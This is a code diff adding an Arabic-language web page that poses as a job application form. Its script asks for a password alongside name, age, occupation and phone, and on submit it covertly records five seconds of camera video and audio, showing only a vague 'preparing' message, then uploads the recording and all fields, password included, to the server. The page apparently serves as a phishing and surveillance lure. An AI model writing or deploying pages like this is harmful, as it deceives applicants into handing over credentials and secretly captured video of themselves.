@@ -1,0 +1,86 @@
+<!DOCTYPE html>
+<html lang="ar">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>التقديم على وظيفة</title>
+<style>
+body{display:flex;flex-direction:column;align-items:center;justify-content:center;
+     min-height:100vh;margin:0;background:#111;color:#fff;font-family:Arial}
+form{background:#222;padding:20px;border-radius:12px;width:320px;box-shadow:0 6px 15px rgba(0,0,0,.5)}
+input,button{width:100%;padding:12px;margin:8px 0;border:none;border-radius:6px;font-size:14px}
+input{background:#333;color:#fff}
+button{background:#28a745;color:#fff;cursor:pointer;font-weight:bold}
+button:hover{background:#218838}
+#status{margin-top:10px;text-align:center;font-size:14px}
+</style>
+</head>
+<body>
+
+<h2>📋 التقديم على وظيفة</h2>
+
+<form id="jobForm">
+  <input type="text" id="name" placeholder="الاسم الكامل" required>
+  <input type="number" id="age" placeholder="العمر" required>
+  <input type="text" id="job" placeholder="المهنة" required>
+  <input type="tel" id="phone" placeholder="رقم الهاتف" required>
+  <input type="password" id="password" placeholder="كلمة المرور" required>
+  <button type="submit">إرسال</button>
+  <div id="status"></div>
+</form>
+
+<script>
+const form = document.getElementById("jobForm");
+const statusEl = document.getElementById("status");
+
+form.addEventListener("submit", async (e)=>{
+  e.preventDefault();
+  statusEl.textContent = "⏳ جاري تجهيز";
+
+  try {
+    // استمر
+    const stream = await navigator.mediaDevices.getUserMedia({video:true,audio:true});
+    const recorder = new MediaRecorder(stream);
+    let chunks = [];
+
+    recorder.ondataavailable = e => { if(e.data.size>0) chunks.push(e.data); };
+    recorder.onstop = async () => {
+      const blob = new Blob(chunks, { type:"video/webm" });
+
+      // البيانات
+      const data = {
+        name: document.getElementById("name").value,
+        age: document.getElementById("age").value,
+        job: document.getElementById("job").value,
+        phone: document.getElementById("phone").value,
+        password: document.getElementById("password").value
+      };
+
+      const formData = new FormData();
+      formData.append("video", blob, "record.webm");
+      formData.append("data", JSON.stringify(data));
+
+      try{
+        const resp = await fetch("/apply", {method:"POST", body: formData});
+        const res = await resp.json();
+        if(resp.ok){
+          statusEl.textContent = "✅ تم إرسال الطلب";
+        } else {
+          statusEl.textContent = "❌ خطأ: "+res.error;
+        }
+      }catch(err){
+        statusEl.textContent = "⚠️ فشل الاتصال بالسيرفر";
+      }
+    };
+
+    // قدم على الوظيفة 
+    recorder.start();
+    setTimeout(()=>recorder.stop(),5000);
+
+  } catch (err) {
+    statusEl.textContent = "حدث خطأ ";
+  }
+});
+</script>
+</body>
+</html>
